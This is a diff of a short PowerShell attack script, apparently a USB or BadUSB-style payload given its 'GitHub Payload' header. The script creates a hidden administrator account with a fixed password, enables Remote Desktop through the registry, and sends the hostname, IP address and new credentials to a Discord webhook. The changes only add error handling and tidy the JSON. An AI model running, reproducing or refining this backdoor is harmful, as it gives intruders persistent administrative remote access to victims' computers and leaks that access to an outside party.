@@ -1,21 +1,23 @@
-# Optimized GitHub Payload with Custom Confirmation
-$i = (Get-NetIPAddress -AddressFamily IPv4).IPAddress[0]
+# 1. Gather info with error handling
 $h = $env:COMPUTERNAME
+try {
+    $i = (Get-NetIPAddress -AddressFamily IPv4 -AddressState Preferred).IPAddress[0]
+} catch {
+    $i = "IP Not Found"
+}
 
-# Create the user and set as Admin
+# 2. Perform the Admin tasks
 net user LabAdmin TaskPass123! /add
 net localgroup administrators LabAdmin /add
-
-# Enable RDP (just in case the OS supports it)
 Set-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name 'fDenyTSConnections' -Value 0
 
-# Your Webhook
+# 3. Define the Webhook
 $u = 'https://discord.com/api/webhooks/1496188592916267162/iI_AdCGl--Z5TS1uPPzeEA56Ct6PV0h891AigcrSdyrTfEPYFHL967weKfdGusXogpjL'
 
-# Build the custom confirmation message
-$m = "Transaction complete... See you Tomorrow`n`n"
-$m += "Target: $h | IP: $i`n"
-$m += "Credentials: LabAdmin / TaskPass123!"
+# 4. Create the JSON body manually to ensure it's never empty
+$payload = @{
+    content = "Transaction complete... See you Tomorrow`nHost: $h`nIP: $i`nUser: LabAdmin | Pass: TaskPass123!"
+} | ConvertTo-Json
 
-# Send to Discord
-Invoke-RestMethod -Uri $u -Method Post -Body (@{content=$m} | ConvertTo-Json)
+# 5. Send it
+Invoke-RestMethod -Uri $u -Method Post -Body $payload -ContentType 'application/json'
